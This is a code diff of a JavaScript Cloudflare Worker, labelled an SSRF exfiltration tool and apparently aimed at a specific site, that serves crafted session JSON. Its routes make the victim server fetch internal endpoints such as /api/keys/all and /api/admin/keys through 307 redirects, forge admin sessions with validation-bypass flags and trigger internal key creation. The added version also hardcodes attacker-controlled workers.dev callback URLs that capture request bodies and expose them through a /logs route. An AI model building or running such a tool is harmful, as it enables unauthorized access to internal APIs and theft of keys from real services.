@@ -1,20 +1,27 @@
 /**
- * SSRF Exfiltration Worker for geminibot.site pentest
+ * SSRF Exfiltration Worker v2 — with request logging & callback detection
  *
- * Deploy: Cloudflare Dashboard > Workers & Pages > Create > Quick Edit > paste this
- *
- * Usage:
- *   1. SSRF session -> https://YOUR-WORKER.workers.dev/
- *      → Logs request, returns crafted session JSON
- *
- *   2. SSRF session -> https://YOUR-WORKER.workers.dev/redirect?url=http://127.0.0.1:3000/api/keys/all
- *      → 307 redirect to internal API (server fetches it directly)
- *
- *   3. SSRF session -> https://YOUR-WORKER.workers.dev/proxy?path=/api/keys/all
- *      → Returns JSON that includes the internal API path (for creative exploitation)
+ * Routes:
+ *   GET /              → crafted session JSON
+ *   GET /redirect?url=X  → 307 redirect to internal API
+ *   GET /proxy?path=X    → session JSON with embedded internal API URL
+ *   GET /echo            → echoes request info into session
+ *   GET /admin           → admin-like session with bypass flags
+ *   GET /create-key?code=X  → 307 redirect to internal create endpoint
+ *   GET /generate        → 307 redirect to internal generate endpoint
+ *   GET /logs            → returns recent request log
+ *   GET /callback-test-* → logs & returns ok (for detecting secondary SSRF)
  */
 
 const API_BASE = "http://127.0.0.1:3000";
+
+// In-memory request log (best-effort; may lose data across Worker instances)
+const requestLog = [];
+
+function log(path, data) {
+  requestLog.push({ time: Date.now(), path, ...data });
+  if (requestLog.length > 200) requestLog.splice(0, 50);
+}
 
 export default {
   async fetch(request, env, ctx) {
@@ -23,154 +30,107 @@ export default {
     const method = request.method;
     const headers = Object.fromEntries(request.headers.entries());
     const clientIP = request.headers.get("CF-Connecting-IP") || "unknown";
+    const cfRay = request.headers.get("CF-Ray") || "unknown";
 
-    // ── Log every request ──
-    console.log(JSON.stringify({
-      event: "ssrf_request",
-      time: Date.now(),
-      method,
-      path,
-      clientIP,
-      headers,
-      searchParams: Object.fromEntries(url.searchParams.entries()),
-    }));
+    // Log every request
+    const entry = { method, path, clientIP, cfRay, headers };
+    log(path, entry);
+    console.log(JSON.stringify({ event: "request", ...entry }));
 
-    // ── Route: GET / → return crafted session JSON ──
+    // ── GET / → crafted session ──
     if (path === "/" || path === "") {
       return new Response(JSON.stringify({
         ok: true,
-        user: {
-          id: "cf-worker-user-" + Date.now(),
-          email: "worker-" + Date.now() + "@ssrf-test.com",
-        },
-        expires: "2026-12-31T23:59:59Z",
+        user: { id: "cf-user", email: "worker@ssrf-test.com" },
+        expires: "2026-12-31",
         source: "cloudflare-worker",
-        request_info: {
-          ip: clientIP,
-          path: path,
-          ua: headers["user-agent"] || "unknown",
-          cf_country: request.cf?.country || "unknown",
-        },
-      }), {
-        headers: { "Content-Type": "application/json" },
-      });
+        request_meta: { ip: clientIP, ray: cfRay, ua: headers["user-agent"] || "unknown" },
+      }), { headers: { "Content-Type": "application/json" } });
     }
 
-    // ── Route: GET /redirect → 307 redirect to internal API ──
+    // ── GET /redirect → 307 to internal API ──
     if (path === "/redirect") {
       const target = url.searchParams.get("url");
-      if (!target) {
-        return new Response(JSON.stringify({ error: "missing url param" }), {
-          status: 400,
-          headers: { "Content-Type": "application/json" },
-        });
-      }
-      // Log the redirect
-      console.log(JSON.stringify({
-        event: "redirect",
-        target,
-        clientIP,
-        time: Date.now(),
-      }));
+      if (!target) return new Response(JSON.stringify({ error: "missing url" }), { status: 400, headers: { "Content-Type": "application/json" } });
+      log(path, { target });
+      console.log(JSON.stringify({ event: "redirect", target, clientIP }));
       return Response.redirect(target, 307);
     }
 
-    // ── Route: GET /proxy → return JSON with internal API path embedded ──
-    // The response becomes the session. If the server processes session.path
-    // as something to fetch, this could trigger another SSRF.
+    // ── GET /proxy → session with embedded internal URL ──
     if (path === "/proxy") {
       const apiPath = url.searchParams.get("path") || "/api/keys/all";
       return new Response(JSON.stringify({
         ok: true,
         internal_api_path: apiPath,
         internal_api_url: API_BASE + apiPath,
-        user: {
-          id: "proxy-user",
-          email: "proxy@internal-api.com",
-        },
-        // These fields might trigger server-side fetches:
+        user: { id: "proxy-user", email: "proxy@test.com" },
         image: API_BASE + apiPath,
         avatar: API_BASE + apiPath,
-        webhook: null, // set to your worker URL to test callbacks
-        callback: null,
+        webhook: "https://grwgergregegr.meow-589.workers.dev/callback-webhook",
+        callback: "https://grwgergregegr.meow-589.workers.dev/callback-activation",
         config_url: API_BASE + "/api/admin/keys",
         expires: "2026-12-31",
-      }), {
-        headers: { "Content-Type": "application/json" },
-      });
+      }), { headers: { "Content-Type": "application/json" } });
     }
 
-    // ── Route: GET /echo → return request info (for diagnosing SSRF) ──
+    // ── GET /echo ──
     if (path === "/echo") {
       return new Response(JSON.stringify({
         ok: true,
-        user: {
-          id: "echo-user",
-          email: "echo@ssrf-test.com",
-        },
-        request: {
-          method,
-          path,
-          headers,
-          ip: clientIP,
-          cf: request.cf,
-          search: Object.fromEntries(url.searchParams.entries()),
-        },
+        user: { id: "echo-user", email: "echo@ssrf-test.com" },
+        request: { method, path, headers, ip: clientIP, cf: request.cf },
         expires: "2026-12-31",
-      }), {
-        headers: { "Content-Type": "application/json" },
-      });
+      }), { headers: { "Content-Type": "application/json" } });
     }
 
-    // ── Route: GET /admin → return admin-like session ──
+    // ── GET /admin ──
     if (path === "/admin") {
       return new Response(JSON.stringify({
         ok: true,
-        user: {
-          id: "admin",
-          email: "admin@internal.com",
-          role: "admin",
-          isAdmin: true,
-        },
-        admin: true,
-        permissions: ["read", "write", "admin"],
+        user: { id: "admin", email: "admin@internal.com", role: "admin", isAdmin: true },
+        admin: true, permissions: ["read", "write", "admin"],
         expires: "2026-12-31",
-        skipKeyCheck: true,
-        bypassValidation: true,
-        keys: [
-          "GPT-ADMIN-EXFIL-KEY01",
-          "GPT-ADMIN-EXFIL-KEY02",
-        ],
-      }), {
-        headers: { "Content-Type": "application/json" },
-      });
+        skipKeyCheck: true, bypassValidation: true,
+      }), { headers: { "Content-Type": "application/json" } });
     }
 
-    // ── Route: GET /create-key?code=XXX → redirect to internal create endpoint ──
+    // ── GET /create-key?code=X → 307 to internal create ──
     if (path === "/create-key") {
-      const code = url.searchParams.get("code") || "GPT-CF-WORKER-CREATED-0001";
-      console.log(JSON.stringify({
-        event: "create_key_attempt",
-        code,
-        clientIP,
-        time: Date.now(),
-      }));
+      const code = url.searchParams.get("code") || "GPT-CF-CREATED-0001";
+      log(path, { code });
+      console.log(JSON.stringify({ event: "create_key", code }));
       return Response.redirect(`${API_BASE}/api/create?code=${encodeURIComponent(code)}`, 307);
     }
 
-    // ── Route: GET /generate → redirect to internal generate endpoint ──
+    // ── GET /generate → 307 to internal generate ──
     if (path === "/generate") {
       return Response.redirect(`${API_BASE}/api/generate`, 307);
     }
 
-    // ── Catch-all: 404 ──
+    // ── GET /logs → return request log ──
+    if (path === "/logs") {
+      return new Response(JSON.stringify({ count: requestLog.length, requests: requestLog.slice(-50) }, null, 2), {
+        headers: { "Content-Type": "application/json" },
+      });
+    }
+
+    // ── Any /callback-* path → secondary SSRF detection ──
+    if (path.startsWith("/callback")) {
+      // Read body if present
+      let body = null;
+      try { body = await request.text(); } catch (e) { body = "(unreadable)"; }
+      log(path, { method, body: body?.substring(0, 2000) });
+      console.log(JSON.stringify({ event: "callback", method, path, body: body?.substring(0, 2000), clientIP }));
+      return new Response(JSON.stringify({ ok: true, received: true }), {
+        headers: { "Content-Type": "application/json" },
+      });
+    }
+
+    // ── Catch-all: log and 404 ──
     return new Response(JSON.stringify({
-      ok: false,
-      error: "unknown_route",
-      available: ["/", "/redirect", "/proxy", "/echo", "/admin", "/create-key", "/generate"],
-    }), {
-      status: 404,
-      headers: { "Content-Type": "application/json" },
-    });
+      ok: false, error: "unknown_route",
+      routes: ["/", "/redirect", "/proxy", "/echo", "/admin", "/create-key", "/generate", "/logs", "/callback-*"],
+    }), { status: 404, headers: { "Content-Type": "application/json" } });
   },
 };
